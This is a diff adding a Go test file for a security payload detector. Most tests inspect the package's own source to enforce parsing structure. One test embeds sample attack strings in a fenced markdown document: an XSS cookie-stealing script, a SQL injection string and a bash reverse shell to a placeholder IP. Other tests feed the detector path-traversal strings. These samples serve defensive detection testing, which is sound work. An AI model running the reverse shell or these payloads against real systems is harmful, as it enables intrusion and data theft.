@@ -1,0 +1,392 @@
+package secvec_tests
+
+import (
+	"go/ast"
+	"go/parser"
+	"go/token"
+	"path/filepath"
+	"strings"
+	"testing"
+
+	"github.com/yaklang/minirehs/ragel"
+	"github.com/yaklang/secvec"
+)
+
+func TestFourteenBacktickMarkdownFenceSingleToggle(t *testing.T) {
+
+	fence14 := strings.Repeat("`", 14)
+
+	doc := "# Security Testing Examples\n\n" +
+		"Below are common reference payloads used in the security assessment guide for the staging environment.\n" +
+		"Always execute the checks strictly in the isolated lab with proper authorization.\n\n" +
+		fence14 + "markdown\n" +
+		"<script>alert(document.cookie)</script>\n" +
+		"1' OR '1'='1\n" +
+		"bash -i >& /dev/tcp/192.0.2.10/4444 0>&1\n" +
+		fence14 + "\n\n" +
+		"Please ensure that all input validation controls in the gateway block the examples above with zero bypasses before shipping.\n"
+
+	for _, reader := range actionProfiles(t, secvec.PayloadActionOptions{}) {
+		var xss, shell ragel.ChainProgress
+		var called bool
+		endCtx, err := reader.ScanFrom([]byte(doc), 0, func(a ragel.FlowActions) {
+			called = true
+			var ok bool
+			xss, ok = a.Chain(ragel.TrackRaw, "xss_script_open")
+			if !ok {
+				t.Fatal("missing xss_script_open")
+			}
+			shell, ok = a.Chain(ragel.TrackRaw, "cmd_shell_exec")
+			if !ok {
+				t.Fatal("missing cmd_shell_exec")
+			}
+		})
+		if err != nil || !called {
+			t.Fatalf("action delivery failed: %v", err)
+		}
+		if (endCtx & ragel.CtxMarkdownFence) != 0 {
+			t.Fatalf("expected CtxMarkdownFence closed after balanced 14-backtick fences, endCtx=%#x", endCtx)
+		}
+		if unf := xss.Unfenced; unf != 0 {
+			t.Fatalf("expected 0 unfenced xssScriptOpen hits inside 14-backtick fence, got %d", unf)
+		}
+		if unf := shell.Unfenced; unf != 0 {
+			t.Fatalf("expected 0 unfenced cmdShellExec hits inside 14-backtick fence, got %d", unf)
+		}
+
+	}
+	rep := secvec.AnalyzeDocument([]byte(doc), secvec.SensitivityBalanced)
+	if rep.DominantGenre == "attack" {
+		t.Fatalf("expected 14-backtick fenced doc not to classify as DominantGenre=attack; report=%+v", rep)
+	}
+}
+
+// Once a relative reference is invalid, later matches still belong to
+// their own fence and track. Only additional reference windows are inert.
+func TestRelativeReferenceGuard(t *testing.T) {
+	for _, reader := range actionProfiles(t, secvec.PayloadActionOptions{InlineDecode: true}) {
+		for _, tc := range []struct {
+			raw               string
+			start             ragel.ContextFlag
+			track             ragel.TrackKind
+			unfenced, invalid bool
+		}{
+			{"(../../images/banner.png)", 0, ragel.TrackRaw, true, false},
+			{"../guide.md", 0, ragel.TrackRaw, true, true},
+			{"../guide.md", ragel.CtxMarkdownFence, ragel.TrackRaw, false, true},
+			{"../guide.md\n" + strings.Repeat("`", 3) + "\n../index.md", ragel.CtxMarkdownFence, ragel.TrackRaw, true, true},
+			{"%2E%2E%2Fdocs%2Fguide.md", 0, ragel.TrackDecoded, true, true},
+			{"%28..%2F..%2Fimages%2Fbanner.png%29", 0, ragel.TrackDecoded, true, false},
+			{strings.Repeat("../", 64) + "path", 0, ragel.TrackRaw, true, true},
+			{"(../docs/readme)", 0, ragel.TrackRaw, true, false},
+		} {
+			b := []byte(tc.raw)
+			n := 0
+			err := reader.ScanBatch([][]byte{b}, tc.start, func(i int, a ragel.FlowActions) {
+				n++
+				if i != 0 {
+					t.Fatalf("unexpected index %d", i)
+				}
+				seen := namedFlag(t, a, tc.track, "has_dot_dot_slash")
+				invalid := namedFlag(t, a, tc.track, "rel_path_invalid")
+				unfenced := namedUnfenced(t, a, tc.track, "has_dot_dot_slash")
+				if !seen || invalid != tc.invalid || unfenced != tc.unfenced {
+					t.Fatalf("reference %q track %d start %d observed=%v invalid=%v unfenced=%v", tc.raw, tc.track, tc.start, seen, invalid, unfenced)
+				}
+			})
+			if err != nil || n != 1 {
+				t.Fatalf("batch delivery count %d: %v", n, err)
+			}
+		}
+	}
+}
+
+// Field-name spelling, the line marker and the role share the header
+// grammar. A second name switch in the dissection path would bypass the
+// same identity used for trusted names and malformed fields.
+func TestHTTPHeaderRoleDispatch(t *testing.T) {
+	fset := token.NewFileSet()
+	f, err := parser.ParseFile(fset, filepath.Join("..", "http_flow.go"), nil, 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	seen := map[string]int{"requestHead.OpenHeader": 0, "requestHead.CloseCookie": 0, "responseHead.SplitHeader": 0}
+	for _, decl := range f.Decls {
+		fn, ok := decl.(*ast.FuncDecl)
+		if !ok || fn.Name.Name != "dissectHTTP" {
+			continue
+		}
+		ast.Inspect(fn.Body, func(node ast.Node) bool {
+			call, ok := node.(*ast.CallExpr)
+			if !ok {
+				return true
+			}
+			switch x := call.Fun.(type) {
+			case *ast.SelectorExpr:
+				id, ok := x.X.(*ast.Ident)
+				if !ok {
+					return true
+				}
+				callName := id.Name + "." + x.Sel.Name
+				if _, known := seen[callName]; known {
+					seen[callName]++
+				}
+				if callName == "requestHead.SplitHeader" {
+					t.Errorf("%s: cookie and physical header must use the same cursor", fset.Position(call.Pos()))
+				}
+				switch id.Name {
+				case "httpHeaderLines", "requestHeaderTokens", "responseHeaderTokens", "requestHTTPPlan", "responseHTTPPlan":
+					t.Errorf("%s: use the header frame that owns the wire offset", fset.Position(call.Pos()))
+				case "requestHeaderPlan", "responseHeaderPlan":
+					if x.Sel.Name == "Prefix" || x.Sel.Name == "Split" {
+						t.Errorf("%s: reuse the compiled key identity", fset.Position(call.Pos()))
+					}
+				}
+			case *ast.Ident:
+				if x.Name == "hasRawTEAnomaly" {
+					t.Errorf("%s: consume the transfer-control projection", fset.Position(call.Pos()))
+				}
+				if x.Name == "string" && len(call.Args) == 1 {
+					if key, ok := call.Args[0].(*ast.Ident); ok && key.Name == "kLow" {
+						t.Errorf("%s: use the compiled role for header dispatch", fset.Position(call.Pos()))
+					}
+				}
+			}
+			return true
+		})
+	}
+	for name, n := range seen {
+		if n != 1 {
+			t.Errorf("%s has %d framing sites, want one", name, n)
+		}
+	}
+}
+
+// A prefilter may certify a field or enqueue it unchanged. Incomplete
+// speculative lanes would need a second execution on the same input.
+func TestHTTPUnresolvedFieldsHaveOneExecution(t *testing.T) {
+	files := token.NewFileSet()
+	for _, path := range []string{"http_regions.go", "sparse_active_v042.go"} {
+		f, err := parser.ParseFile(files, filepath.Join("..", path), nil, 0)
+		if err != nil {
+			t.Fatal(err)
+		}
+		ast.Inspect(f, func(n ast.Node) bool {
+			if s, ok := n.(*ast.SelectorExpr); ok {
+				method := s.Sel.Name
+				if method == "MaterializeCurrent" || strings.HasPrefix(method, "Push") && strings.HasSuffix(method, "ZeroSignal") {
+					t.Errorf("%s must use one complete region execution, found %s", files.Position(s.Pos()), method)
+				}
+			}
+			return true
+		})
+	}
+}
+
+// Consumers of committed fields may not reconstruct the transport.
+func TestHTTPCommittedFieldTransport(t *testing.T) {
+	files := token.NewFileSet()
+	for path, names := range map[string][]string{
+		"field_reference_plan.go":       {"redirectSchemeEnd", "qualifiedRedirectHost", "cleanRedirectHost", "bareScore"},
+		"rules_uri_ssrf.go":             {"authorityScores", "scoreHostNumbers", "scoreObfuscatedNumericHost", "redirectInput", "useLeadingAuthority", "project", "consume", "OnEOF"},
+		"http_wire_integrity.go":        {"parseFlexibleIPv4"},
+		"http_field_plan.go":            {"cookieListField", "cookieLabel", "isStrictCleanEmailAddr", "isFastZeroSignalIdentifier", "referencePage", "webPrefix"},
+		"rules_launch_assembly.go":      {"commandAssembly"},
+		"rules_launch_setting.go":       {"originalLaunch"},
+		"rules_launch_spelling.go":      {"escapedNativeProgram"},
+		"field_path_labels.go":          {"filenamePath", "hasUploadDirSegment"},
+		"rules_upload_artifact.go":      {"extensionClasses", "hasTailExecExt", "hasTailPrimaryScriptExt", "tailSafeExtDot"},
+		"payload_embed.go":              {"cleanNumberLiteral", "isStrictCleanNumericScalar"},
+		"morpheme_detection.go":         {"readView"},
+		"rules_object_template.go":      {"deserLitPreGate"},
+		"payload_scalar_proof.go":       {"scalarHead", "scalarGenericProduct", "scalarProduct", "scalarCue", "canObjectTemplatePreMask"},
+		"field_literals.go":             {"objectBoundary", "marshalToken", "escapedSeparator"},
+		"island_lamps_v042.go":          {"checkJSONDuplicateKeysAndDepthL2"},
+		"http_obfuscated_param.go":      {"matchDirectCore", "matchMarkup", "matchKnownDatabaseSyntax", "matchShellOperands", "matchPeeledCore", "inspectParameterFacts"},
+		"http_screen.go":                {"context"},
+		"http_html_example.go":          {"verifiedHTMLExample"},
+		"http_structure.go":             {"verifiedCaption"},
+		"http_structured_doc_verify.go": {"verifiedInertXMLDocument", "verifiedInertCodeConfigSnippet"},
+		"http_template_verify.go":       {"verifiedDeclarativeTemplate"},
+		"http_orm_sql_field.go":         {"verifiedORMQuery"},
+		"http_admission_text.go":        {"tagField", "cookieRecordField", "projectAdmission", "labelRoles", "telemetryField", "isStrictCleanClientHintBrandList"},
+	} {
+		f, err := parser.ParseFile(files, filepath.Join("..", path), nil, 0)
+		if err != nil {
+			t.Fatal(err)
+		}
+		for _, name := range names {
+			found := false
+			for _, decl := range f.Decls {
+				fn, ok := decl.(*ast.FuncDecl)
+				if !ok || fn.Name.Name != name {
+					continue
+				}
+				found = true
+				ast.Inspect(fn.Body, func(n ast.Node) bool {
+					if path == "payload_scalar_proof.go" || path == "field_reference_plan.go" || path == "rules_uri_ssrf.go" || path == "http_wire_integrity.go" || path == "http_field_plan.go" || path == "payload_embed.go" || path == "rules_upload_artifact.go" || path == "field_path_labels.go" {
+						switch n.(type) {
+						case *ast.ForStmt, *ast.RangeStmt:
+							t.Errorf("%s: field grammars belong to Minirehs", files.Position(n.Pos()))
+						}
+					}
+					if path == "island_lamps_v042.go" {
+						switch n.(type) {
+						case *ast.IndexExpr, *ast.ForStmt, *ast.RangeStmt:
+							t.Errorf("%s: consume scoped key facts without scanning input", files.Position(n.Pos()))
+						}
+					}
+					call, ok := n.(*ast.CallExpr)
+					if !ok {
+						return true
+					}
+					var id string
+					switch c := call.Fun.(type) {
+					case *ast.Ident:
+						id = c.Name
+					case *ast.SelectorExpr:
+						id = c.Sel.Name
+					}
+					switch path {
+					case "rules_uri_ssrf.go", "field_reference_plan.go", "http_wire_integrity.go", "rules_upload_artifact.go", "payload_embed.go", "http_field_plan.go", "rules_object_template.go", "field_literals.go", "payload_scalar_proof.go":
+						switch id {
+						case "findByte", "findLastByte", "IndexByte", "LastIndexByte", "seekToken", "hasToken", "hasYsoserialFast", "hasDotMarshalLoadFast", "sliceHasPrefixASCII", "sliceHasSuffixASCII", "sliceEqualASCII":
+							t.Errorf("%s: %s must use the compiled field dictionary", files.Position(n.Pos()), name)
+						}
+					}
+					if path == "morpheme_detection.go" {
+						switch id {
+						case "FeedProjected", "FeedChunk", "InsertTransportBoundary", "Reset", "Finish":
+							t.Errorf("%s: field reduction belongs to Minirehs", files.Position(n.Pos()))
+						}
+					}
+					if path == "http_obfuscated_param.go" {
+						switch id {
+						case "peekPeelCues", "peelBucket", "peelHit":
+							t.Errorf("%s: %s must consume committed dictionary facts", files.Position(n.Pos()), name)
+						case "IndexByte", "IndexAny", "Contains", "containsAnyFold", "containsMIMEFoldASCII":
+							if len(call.Args) > 0 {
+								if base, ok := call.Args[0].(*ast.Ident); ok && (base.Name == "b" || base.Name == "p") {
+									t.Errorf("%s: repeated whole-view %s in %s", files.Position(n.Pos()), id, name)
+								}
+							}
+						}
+					}
+					if path == "rules_launch_spelling.go" {
+						switch id {
+						case "findByte", "findLastByte", "takeOperand", "seekToken":
+							t.Errorf("%s: consume the committed marker and word spans", files.Position(n.Pos()))
+						}
+					}
+					switch id {
+					case "FeedChunk", "Decode", "unhex", "singlePercentDecodeUTF8", "singlePercentDecodeKeepNul", "unescapeJSONFieldView", "decodeJSONField", "decodeSingleLayerPercentPreC99", "percentDecodePreserveCase":
+						t.Errorf("%s: %s must use the committed field spelling", files.Position(n.Pos()), id)
+					}
+					return true
+				})
+			}
+			if !found {
+				t.Errorf("missing tracked field consumer %s in %s", name, path)
+			}
+		}
+	}
+}
+
+// Activation in SecVec may declare the automaton or format its event
+// list. The field bytes are traversed only by the Minirehs plan.
+func TestIslandActivationUsesCompiledPlan(t *testing.T) {
+	files := token.NewFileSet()
+	f, err := parser.ParseFile(files, filepath.Join("..", "island_lamps_v042.go"), nil, 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	targets := map[string]string{"igniteL1ASCII": "buf", "igniteL1Symbols": "raw"}
+	for _, decl := range f.Decls {
+		fn, ok := decl.(*ast.FuncDecl)
+		if !ok {
+			continue
+		}
+		name := fn.Name.Name
+		raw, ok := targets[name]
+		if !ok {
+			continue
+		}
+		delete(targets, name)
+		count := 0
+		ast.Inspect(fn.Body, func(n ast.Node) bool {
+			switch v := n.(type) {
+			case *ast.IndexExpr:
+				if x, ok := v.X.(*ast.Ident); ok && x.Name == raw {
+					t.Errorf("%s: activation re-reads field bytes", files.Position(n.Pos()))
+				}
+			case *ast.RangeStmt:
+				if x, ok := v.X.(*ast.Ident); ok && x.Name == raw {
+					t.Errorf("%s: activation ranges over the field", files.Position(n.Pos()))
+				}
+			case *ast.SelectorExpr:
+				switch v.Sel.Name {
+				case "Activate":
+					count++
+				case "Next", "Peek", "Word", "Decimal", "Horizontal", "Step", "Prefix", "Classify", "Decode", "FeedChunk", "StartSymbolWord":
+					t.Errorf("%s: activation consumes tokens outside the compiled plan", files.Position(n.Pos()))
+				}
+			}
+			return true
+		})
+		if count != 1 {
+			t.Errorf("%s: expected one activation plan, got %d", name, count)
+		}
+	}
+	if len(targets) > 0 {
+		t.Errorf("unchecked activation entries %v", targets)
+	}
+}
+
+// Expression policy consumes the declared local grammar. The field
+// and component entries must not perform a second lexical pass.
+func TestScriptConsumerUsesOneProjection(t *testing.T) {
+	files := token.NewFileSet()
+	paths := map[string]map[string]string{
+		"rules_browser_script.go":    {"read": "Feed", "browserExpression": "read", "browserScriptCandidate": "", "browserFieldCandidate": ""},
+		"rules_browser_component.go": {"componentHTML": "EvalComponentBytes"},
+	}
+	for path, entries := range paths {
+		f, err := parser.ParseFile(files, filepath.Join("..", path), nil, 0)
+		if err != nil {
+			t.Fatal(err)
+		}
+		for _, decl := range f.Decls {
+			fn, ok := decl.(*ast.FuncDecl)
+			if !ok {
+				continue
+			}
+			name := fn.Name.Name
+			if name == "browserExprPreGate" || name == "isBrowserExprKeyword" {
+				t.Errorf("unexpected additional gate %s", name)
+			}
+			call, active := entries[name]
+			if !active {
+				continue
+			}
+			delete(entries, name)
+			visits := 0
+			ast.Inspect(fn.Body, func(n ast.Node) bool {
+				switch x := n.(type) {
+				case *ast.ForStmt, *ast.RangeStmt:
+					t.Errorf("%s: %s must consume field facts", files.Position(n.Pos()), name)
+				case *ast.CallExpr:
+					if sel, ok := x.Fun.(*ast.SelectorExpr); ok && sel.Sel.Name == call {
+						visits++
+					}
+				}
+				return true
+			})
+			if call != "" && visits != 1 {
+				t.Errorf("%s: expected one %s call, got %d", name, call, visits)
+			}
+		}
+		if len(entries) != 0 {
+			t.Errorf("unverified consumers in %s: %v", path, entries)
+		}
+	}
+}
